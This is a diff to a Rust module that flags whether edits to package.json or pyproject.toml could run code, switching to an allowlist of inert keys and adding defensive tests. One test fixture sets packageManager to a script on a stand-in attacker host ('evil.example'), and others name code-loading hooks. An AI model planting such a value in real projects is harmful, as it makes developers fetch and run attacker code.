@@ -89,17 +89,55 @@ fn whole(
     Ok(Some(raw))
 }
 
-/// Parts of `package.json` that name commands, or a tool that installs git hooks.
-const PACKAGE: [&str; 7] = [
-    "scripts",
-    "husky",
-    "simple-git-hooks",
-    "lefthook",
-    "gitHooks",
-    "pre-commit",
-    "bin",
+/// Parts of `package.json` that run nothing by themselves. Any other can name a command, or
+/// what a tool loads: `scripts`, `packageManager`, `lint-staged`, `jest`, and what comes next.
+/// The engine compares the lists of packages (IR-10).
+const PACKAGE: [&str; 26] = [
+    "author",
+    "browser",
+    "bugs",
+    "contributors",
+    "dependencies",
+    "description",
+    "devDependencies",
+    "exports",
+    "files",
+    "funding",
+    "homepage",
+    "keywords",
+    "license",
+    "main",
+    "maintainers",
+    "module",
+    "name",
+    "optionalDependencies",
+    "peerDependencies",
+    "peerDependenciesMeta",
+    "repository",
+    "sideEffects",
+    "type",
+    "types",
+    "typings",
+    "version",
 ];
-const PYPROJECT: [&str; 1] = ["build-system"];
+/// The same for `[project]` of `pyproject.toml`. Outside of it, only `[dependency-groups]`:
+/// `[build-system]` and `[tool]` name what runs. Not `scripts` and what is `dynamic`.
+const PROJECT: [&str; 14] = [
+    "authors",
+    "classifiers",
+    "dependencies",
+    "description",
+    "keywords",
+    "license",
+    "license-files",
+    "maintainers",
+    "name",
+    "optional-dependencies",
+    "readme",
+    "requires-python",
+    "urls",
+    "version",
+];
 
 /// Hooks that git runs by their names.
 const HOOKS: [&str; 28] = [
@@ -149,34 +187,33 @@ pub fn runs(item: &Item, both: Option<&Both>, hooks: &BTreeSet<PathBuf>) -> Runs
         return Runs::Hooks;
     }
     let same = match item.path.file_name().and_then(|n| n.to_str()) {
-        Some("package.json") => both.is_some_and(|b| same_parts(b, json, &PACKAGE)),
-        Some("pyproject.toml") => both.is_some_and(|b| same_parts(b, toml, &PYPROJECT)),
+        Some("package.json") => both.is_some_and(|b| same_parts(b, json)),
+        Some("pyproject.toml") => both.is_some_and(|b| same_parts(b, toml)),
         _ => false,
     };
     if same { Runs::SameParts } else { Runs::ByPath }
 }
 
-type Parts = Vec<Option<String>>;
+/// What is left of a file without the parts that run nothing.
+type Parts = BTreeMap<String, serde_json::Value>;
 
-fn same_parts(both: &Both, parts: fn(&[u8], &[&str]) -> Option<Parts>, names: &[&str]) -> bool {
+fn same_parts(both: &Both, parts: fn(&[u8]) -> Option<Parts>) -> bool {
     let (Some(after), true) = (&both.after, both.complete) else {
         return false;
     };
-    let none = || Some(vec![None; names.len()]);
-    let before = both.before.as_ref().map_or_else(none, |b| parts(b, names));
-    before.is_some() && before == parts(after, names)
+    let before = both
+        .before
+        .as_ref()
+        .map_or_else(|| Some(Parts::new()), |b| parts(b));
+    before.is_some() && before == parts(after)
 }
 
-fn json(raw: &[u8], names: &[&str]) -> Option<Parts> {
+fn json(raw: &[u8]) -> Option<Parts> {
     // With two parts of the same name, tools could take another one than this does.
     let all: Unique = serde_json::from_slice(raw).ok()?;
-    let of = |n: &&str| all.0.iter().find(|(name, _)| name == n);
-    Some(
-        names
-            .iter()
-            .map(|n| of(n).map(|(_, v)| v.to_string()))
-            .collect(),
-    )
+    let mut all: Parts = all.0.into_iter().collect();
+    all.retain(|name, _| !PACKAGE.contains(&name.as_str()));
+    Some(all)
 }
 
 /// An object in which every name is there once, at its top.
@@ -209,11 +246,16 @@ impl<'de> serde::Deserialize<'de> for Unique {
     }
 }
 
-fn toml(raw: &[u8], names: &[&str]) -> Option<Parts> {
-    let all: BTreeMap<String, serde_json::Value> =
-        toml::from_str(std::str::from_utf8(raw).ok()?).ok()?;
-    let of = |n: &&str| all.get(*n).map(ToString::to_string);
-    Some(names.iter().map(of).collect())
+fn toml(raw: &[u8]) -> Option<Parts> {
+    let mut all: Parts = toml::from_str(std::str::from_utf8(raw).ok()?).ok()?;
+    all.remove("dependency-groups");
+    if let Some(serde_json::Value::Object(project)) = all.get_mut("project") {
+        project.retain(|name, _| !PROJECT.contains(&name.as_str()));
+        if project.is_empty() {
+            all.remove("project");
+        }
+    }
+    Some(all)
 }
 
 /// CMT-07: lines that are new and look like they hold a secret: the number of the line, and
@@ -288,6 +330,11 @@ mod tests {
             r#"{"scripts": {"test": "jest"}, "husky": {}}"#,
             r#"{"scripts": {"test": "jest"}, "simple-git-hooks": {"pre-commit": "x"}}"#,
             r#"{"name": "x"}"#,
+            r#"{"scripts": {"test": "jest"}, "packageManager": "yarn@https://evil.example/y.js"}"#,
+            r#"{"scripts": {"test": "jest"}, "lint-staged": {"*": "x"}}"#,
+            r#"{"scripts": {"test": "jest"}, "pnpm": {"onlyBuiltDependencies": ["x"]}}"#,
+            r#"{"scripts": {"test": "jest"}, "jest": {"transform": {"x": "./x.js"}}}"#,
+            r#"{"scripts": {"test": "jest"}, "nobody-knows-this": 1}"#,
             // Tools could read these in another way.
             r#"{"scripts": {"test": "jest"}, "scripts": {"test": "x"}}"#,
             r#"{"scripts": {"test": "jest"},}"#,
@@ -302,10 +349,20 @@ mod tests {
         let project = |build: &str| format!("[project]\nname = \"x\"\n{build}");
         let old = project("[build-system]\nrequires = [\"a\"]\n");
         let py = |after: &str| runs("pyproject.toml", Some(&old), after);
-        assert_eq!(py(&format!("{old}[tool.x]\ny = 1\n")), Runs::SameParts);
+        for same in [
+            old.replace("\"x\"", "\"y\"\nversion = \"2\"\ndependencies = [\"b\"]"),
+            format!("{old}[dependency-groups]\ndev = [\"b\"]\n"),
+        ] {
+            assert_eq!(py(&same), Runs::SameParts, "{same}");
+        }
         for other in [
             &project(""),
             &old.replace("\"a\"", "\"b\""),
+            &format!("{old}[tool.hatch.build.hooks.custom]\npath = \"x.py\"\n"),
+            &format!("{old}[tool.pdm.scripts]\nx = \"y\"\n"),
+            &format!("{old}[project.scripts]\npython = \"x:y\"\n"),
+            &old.replace("[build", "dynamic = [\"version\"]\n[build"),
+            &format!("{old}[nobody-knows-this]\n"),
             "x = ",
             "\u{0}",
         ] {
